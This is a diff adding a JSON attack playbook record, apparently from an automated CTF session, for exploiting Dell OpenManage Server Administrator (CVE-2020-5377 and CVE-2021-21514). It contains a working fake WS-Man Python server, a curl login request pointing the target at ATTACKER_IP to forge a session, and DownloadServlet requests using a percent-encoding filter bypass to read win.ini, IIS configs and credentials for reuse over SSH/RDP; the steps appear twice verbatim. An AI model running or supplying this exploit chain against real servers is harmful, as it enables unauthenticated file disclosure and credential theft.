@@ -1,0 +1,428 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "possible_secret",
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "dell-omsa-auth-bypass-arbitrary-file-read",
+  "technique_id": "TECH-4BB0122453B353F8",
+  "name": "Dell OMSA Auth Bypass and Arbitrary File Read (CVE-2020-5377 / CVE-2021-21514)",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "windows",
+  "platform": "Dell OpenManage Server Administrator 9.4.x on Windows",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Dell OMSA",
+    "WS-Man",
+    "SOAP",
+    "IIS",
+    "Windows"
+  ],
+  "description": "OMSA's LoginServlet trusts a user-supplied managed-system address and performs WS-Man authentication against it. A fake HTTPS WS-Man endpoint that answers Identify, getuserrightsonly (UserRightsMask 458759), and getaboutinfo (ProductVersion 6.0.3) yields an authenticated JSESSIONID plus a VID path. The DownloadServlet can then read arbitrary files; URL-encoding the final t as %74 bypasses the CVE-2021-21514 filter.",
+  "concept": "Gain unauthenticated file read on a Dell OMSA host and recover IIS configuration, credentials, and protected files.",
+  "objective": "Gain unauthenticated file read on a Dell OMSA host and recover IIS configuration, credentials, and protected files.",
+  "prerequisites": [],
+  "indicators": [
+    "port 1311 HTTPS with title OpenManage",
+    "Dell OMSA version 9.4.0.2 or older",
+    "LoginServlet?flag=true&managedws=false",
+    "DownloadServlet endpoint"
+  ],
+  "flag_method": {
+    "method": "Use the forged OMSA session to read the IIS web.config and then the protected flag/target files directly.",
+    "location": "IIS web root and user desktops",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "The managed-system address in OMSA login is attacker-controlled; a fake WS-Man endpoint can satisfy the authentication exchange.",
+    "The CVE-2021-21514 filter checks literal servlet names, so percent-encoding one character bypasses it.",
+    "DownloadServlet runs with enough privilege to read Administrator desktop files, making post-exploitation privesc unnecessary for file disclosure."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "url": "https://rhinosecuritylabs.com/research/cve-2020-5377-dell-openmanage-server-administrator-file-read",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02",
+    "source_urls": [
+      "https://rhinosecuritylabs.com/research/cve-2020-5377-dell-openmanage-server-administrator-file-read"
+    ]
+  },
+  "source_urls": [
+    "https://rhinosecuritylabs.com/research/cve-2020-5377-dell-openmanage-server-administrator-file-read"
+  ],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Hack Smarter Security: the fake WS-Man server received four SOAP requests, LoginServlet returned a JSESSIONID/VID, and DownloadServle%74 returned applicationHost.config, web.config, user.txt, and the Administrator target list.",
+    "evidence": "HTTP 200 file reads with Content-Disposition from 10.49.134.49:1311. No live flags, passwords, or target names are stored in this playbook.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T18:09:07.948806+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Hack Smarter Security: the fake WS-Man server received four SOAP requests, LoginServlet returned a JSESSIONID/VID, and DownloadServle%74 returned applicationHost.config, web.config, user.txt, and the Administrator target list. HTTP 200 file reads with Content-Disposition from 10.49.134.49:1311. No live flags, passwords, or target names are stored in this playbook.",
+  "when": {
+    "signals": [
+      "Dell OpenManage login page on 1311",
+      "OMSA 9.4.x",
+      "need unauthenticated Windows file read"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": "windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "fingerprint",
+      "order": 1,
+      "phase": "recon",
+      "title": "Confirm OMSA and version",
+      "action": "Fetch the OMSA login page and check the About/footer for version 9.4.x.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk https://TARGET:1311/ | grep -iE 'OpenManage|version|9\\.4'",
+      "commands": [
+        {
+          "shell": "curl -sk https://TARGET:1311/ | grep -iE 'OpenManage|version|9\\.4'",
+          "description": "",
+          "expected": "OpenManage login page and a 9.4.x version."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "OpenManage login page and a 9.4.x version.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect /oma/HelpViewer?file=Redirect&app=oma and the TLS certificate CN.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "fake-wsman",
+      "order": 2,
+      "phase": "setup",
+      "title": "Start a fake WS-Man managed system",
+      "action": "Generate a self-signed cert, then run a Python HTTPS server on 443 that answers the OMSA WS-Man Identify, getuserrightsonly, and getaboutinfo requests.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "openssl req -new -x509 -keyout server.pem -out server.pem -days 365 -nodes -subj '/CN=omsa'; sudo python3 fake_wsman.py",
+      "commands": [
+        {
+          "shell": "openssl req -new -x509 -keyout server.pem -out server.pem -days 365 -nodes -subj '/CN=omsa'; sudo python3 fake_wsman.py",
+          "description": "",
+          "expected": "The fake server listens on 443 and logs SOAP POSTs from the target."
+        }
+      ],
+      "code": "import http.server, ssl, re, html\nclass H(http.server.BaseHTTPRequestHandler):\n    def do_POST(self):\n        b=self.rfile.read(int(self.headers.get('Content-Length',0))).decode('utf-8','replace')\n        d=''\n        if '__00omacmd=getuserrightsonly' in b:\n            d=html.escape('<SMStatus>0</SMStatus><UserRightsMask>458759</UserRightsMask>')\n        if '__00omacmd=getaboutinfo ' in b:\n            d=html.escape('<ProductVersion>6.0.3</ProductVersion>')\n        rid=(re.search(r'>uuid:(.*?)<',b) or [None,''])[1]\n        if d:\n            x='<?xml version=\"1.0\"?><s:Envelope xmlns:s=\"http://www.w3.org/2003/05/soap-envelope\" xmlns:wsa=\"http://schemas.xmlsoap.org/ws/2004/08/addressing\" xmlns:n1=\"http://schemas.dmtf.org/wbem/wscim/1/cim-schema/2/DCIM_OEM_DataAccessModule\"><s:Header><wsa:RelatesTo>uuid:'+rid+'</wsa:RelatesTo></s:Header><s:Body><n1:SendCmd_OUTPUT><n1:ResultCode>0</n1:ResultCode><n1:ReturnValue>'+d+'</n1:ReturnValue></n1:SendCmd_OUTPUT></s:Body></s:Envelope>'\n        else:\n            x='<?xml version=\"1.0\"?><s:Envelope xmlns:s=\"http://www.w3.org/2003/05/soap-envelope\" xmlns:wsmid=\"http://schemas.dmtf.org/wbem/wsman/identity/1/wsmanidentity.xsd\"><s:Body><wsmid:IdentifyResponse><wsmid:ProtocolVersion>http://schemas.dmtf.org/wbem/wsman/1/wsman.xsd</wsmid:ProtocolVersion><wsmid:ProductVendor>Fake Dell Open Manage Server Node</wsmid:ProductVendor><wsmid:ProductVersion>1.0</wsmid:ProductVersion></wsmid:IdentifyResponse></s:Body></s:Envelope>'\n        x=x.encode(); self.send_response(200); self.send_header('Content-Type','application/soap+xml;charset=UTF-8'); self.send_header('Content-Length',str(len(x))); self.end_headers(); self.wfile.write(x)\n    def log_message(self,*a): pass\nctx=ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER); ctx.load_cert_chain('server.pem')\ns=http.server.HTTPServer(('0.0.0.0',443),H); s.socket=ctx.wrap_socket(s.socket,server_side=True); s.serve_forever()",
+      "language": "bash",
+      "tool": "",
+      "expected": "The fake server listens on 443 and logs SOAP POSTs from the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Ensure the target can route back to the attacker IP; open 443 in the firewall.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "login",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Trigger the authentication bypass",
+      "action": "POST to LoginServlet with targetmachine set to the attacker IP and a fake user. OMSA connects to the fake WS-Man server and issues a session.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk -D - -o /dev/null -X POST 'https://TARGET:1311/LoginServlet?flag=true&managedws=false' --data 'manuallogin=true&targetmachine=ATTACKER_IP&user=VULNERABILITY:CVE-2020-5377&password=plz&application=omsa&ignorecertificate=1'",
+      "commands": [
+        {
+          "shell": "curl -sk -D - -o /dev/null -X POST 'https://TARGET:1311/LoginServlet?flag=true&managedws=false' --data 'manuallogin=true&targetmachine=ATTACKER_IP&user=VULNERABILITY:CVE-2020-5377&password=plz&application=omsa&ignorecertificate=1'",
+          "description": "",
+          "expected": "302 with Set-Cookie: JSESSIONID=...;Path=/VID and a Location containing OMSAStart."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "302 with Set-Cookie: JSESSIONID=...;Path=/VID and a Location containing OMSAStart.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Verify the fake server answered all three SOAP commands; retry with a longer timeout.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Read files through DownloadServlet",
+      "action": "Use the session cookie and VID path; URL-encode the final t of DownloadServlet as %74 and URL-encode the Windows path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5CWindows%5Cwin.ini'",
+      "commands": [
+        {
+          "shell": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5CWindows%5Cwin.ini'",
+          "description": "",
+          "expected": "HTTP 200 with Content-Disposition and the requested file bytes."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 200 with Content-Disposition and the requested file bytes.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config to locate IIS site roots, then read each web.config.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "collect",
+      "order": 5,
+      "phase": "post",
+      "title": "Extract credentials and protected files",
+      "action": "Read IIS applicationHost.config and site web.config files for connection strings or appSettings; use recovered credentials over SSH/RDP, or continue reading protected paths directly.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5Cinetpub%5Cwwwroot%5CSITE%5Cweb.config'",
+      "commands": [
+        {
+          "shell": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5Cinetpub%5Cwwwroot%5CSITE%5Cweb.config'",
+          "description": "",
+          "expected": "web.config credentials and paths to user flags or administrator-only data."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "web.config credentials and paths to user flags or administrator-only data.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read the Administrator desktop directly; OMSA often runs with high privileges.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "fingerprint",
+      "order": 1,
+      "phase": "recon",
+      "title": "Confirm OMSA and version",
+      "action": "Fetch the OMSA login page and check the About/footer for version 9.4.x.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk https://TARGET:1311/ | grep -iE 'OpenManage|version|9\\.4'",
+      "commands": [
+        {
+          "shell": "curl -sk https://TARGET:1311/ | grep -iE 'OpenManage|version|9\\.4'",
+          "description": "",
+          "expected": "OpenManage login page and a 9.4.x version."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "OpenManage login page and a 9.4.x version.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect /oma/HelpViewer?file=Redirect&app=oma and the TLS certificate CN.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "fake-wsman",
+      "order": 2,
+      "phase": "setup",
+      "title": "Start a fake WS-Man managed system",
+      "action": "Generate a self-signed cert, then run a Python HTTPS server on 443 that answers the OMSA WS-Man Identify, getuserrightsonly, and getaboutinfo requests.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "openssl req -new -x509 -keyout server.pem -out server.pem -days 365 -nodes -subj '/CN=omsa'; sudo python3 fake_wsman.py",
+      "commands": [
+        {
+          "shell": "openssl req -new -x509 -keyout server.pem -out server.pem -days 365 -nodes -subj '/CN=omsa'; sudo python3 fake_wsman.py",
+          "description": "",
+          "expected": "The fake server listens on 443 and logs SOAP POSTs from the target."
+        }
+      ],
+      "code": "import http.server, ssl, re, html\nclass H(http.server.BaseHTTPRequestHandler):\n    def do_POST(self):\n        b=self.rfile.read(int(self.headers.get('Content-Length',0))).decode('utf-8','replace')\n        d=''\n        if '__00omacmd=getuserrightsonly' in b:\n            d=html.escape('<SMStatus>0</SMStatus><UserRightsMask>458759</UserRightsMask>')\n        if '__00omacmd=getaboutinfo ' in b:\n            d=html.escape('<ProductVersion>6.0.3</ProductVersion>')\n        rid=(re.search(r'>uuid:(.*?)<',b) or [None,''])[1]\n        if d:\n            x='<?xml version=\"1.0\"?><s:Envelope xmlns:s=\"http://www.w3.org/2003/05/soap-envelope\" xmlns:wsa=\"http://schemas.xmlsoap.org/ws/2004/08/addressing\" xmlns:n1=\"http://schemas.dmtf.org/wbem/wscim/1/cim-schema/2/DCIM_OEM_DataAccessModule\"><s:Header><wsa:RelatesTo>uuid:'+rid+'</wsa:RelatesTo></s:Header><s:Body><n1:SendCmd_OUTPUT><n1:ResultCode>0</n1:ResultCode><n1:ReturnValue>'+d+'</n1:ReturnValue></n1:SendCmd_OUTPUT></s:Body></s:Envelope>'\n        else:\n            x='<?xml version=\"1.0\"?><s:Envelope xmlns:s=\"http://www.w3.org/2003/05/soap-envelope\" xmlns:wsmid=\"http://schemas.dmtf.org/wbem/wsman/identity/1/wsmanidentity.xsd\"><s:Body><wsmid:IdentifyResponse><wsmid:ProtocolVersion>http://schemas.dmtf.org/wbem/wsman/1/wsman.xsd</wsmid:ProtocolVersion><wsmid:ProductVendor>Fake Dell Open Manage Server Node</wsmid:ProductVendor><wsmid:ProductVersion>1.0</wsmid:ProductVersion></wsmid:IdentifyResponse></s:Body></s:Envelope>'\n        x=x.encode(); self.send_response(200); self.send_header('Content-Type','application/soap+xml;charset=UTF-8'); self.send_header('Content-Length',str(len(x))); self.end_headers(); self.wfile.write(x)\n    def log_message(self,*a): pass\nctx=ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER); ctx.load_cert_chain('server.pem')\ns=http.server.HTTPServer(('0.0.0.0',443),H); s.socket=ctx.wrap_socket(s.socket,server_side=True); s.serve_forever()",
+      "language": "bash",
+      "tool": "",
+      "expected": "The fake server listens on 443 and logs SOAP POSTs from the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Ensure the target can route back to the attacker IP; open 443 in the firewall.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "login",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Trigger the authentication bypass",
+      "action": "POST to LoginServlet with targetmachine set to the attacker IP and a fake user. OMSA connects to the fake WS-Man server and issues a session.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk -D - -o /dev/null -X POST 'https://TARGET:1311/LoginServlet?flag=true&managedws=false' --data 'manuallogin=true&targetmachine=ATTACKER_IP&user=VULNERABILITY:CVE-2020-5377&password=plz&application=omsa&ignorecertificate=1'",
+      "commands": [
+        {
+          "shell": "curl -sk -D - -o /dev/null -X POST 'https://TARGET:1311/LoginServlet?flag=true&managedws=false' --data 'manuallogin=true&targetmachine=ATTACKER_IP&user=VULNERABILITY:CVE-2020-5377&password=plz&application=omsa&ignorecertificate=1'",
+          "description": "",
+          "expected": "302 with Set-Cookie: JSESSIONID=...;Path=/VID and a Location containing OMSAStart."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "302 with Set-Cookie: JSESSIONID=...;Path=/VID and a Location containing OMSAStart.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Verify the fake server answered all three SOAP commands; retry with a longer timeout.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Read files through DownloadServlet",
+      "action": "Use the session cookie and VID path; URL-encode the final t of DownloadServlet as %74 and URL-encode the Windows path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5CWindows%5Cwin.ini'",
+      "commands": [
+        {
+          "shell": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5CWindows%5Cwin.ini'",
+          "description": "",
+          "expected": "HTTP 200 with Content-Disposition and the requested file bytes."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 200 with Content-Disposition and the requested file bytes.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config to locate IIS site roots, then read each web.config.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "collect",
+      "order": 5,
+      "phase": "post",
+      "title": "Extract credentials and protected files",
+      "action": "Read IIS applicationHost.config and site web.config files for connection strings or appSettings; use recovered credentials over SSH/RDP, or continue reading protected paths directly.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5Cinetpub%5Cwwwroot%5CSITE%5Cweb.config'",
+      "commands": [
+        {
+          "shell": "curl -sk --path-as-is -H 'Cookie: JSESSIONID=SID' 'https://TARGET:1311/VID/DownloadServle%74?help=Certificate&app=oma&vid=VID&file=C%3A%5Cinetpub%5Cwwwroot%5CSITE%5Cweb.config'",
+          "description": "",
+          "expected": "web.config credentials and paths to user flags or administrator-only data."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "web.config credentials and paths to user flags or administrator-only data.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read the Administrator desktop directly; OMSA often runs with high privileges.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python3",
+    "openssl",
+    "curl",
+    "requests"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "secret_redaction",
+      "fields": [
+        "steps[3].command"
+      ],
+      "action": "review_and_move_to_challenge_context",
+      "at": "2026-12-02T18:09:07.949644+00:00"
+    }
+  ],
+  "created_at": "2026-12-02T18:09:07.949667+00:00",
+  "updated_at": "2026-12-02T18:09:07.970702+00:00"
+}
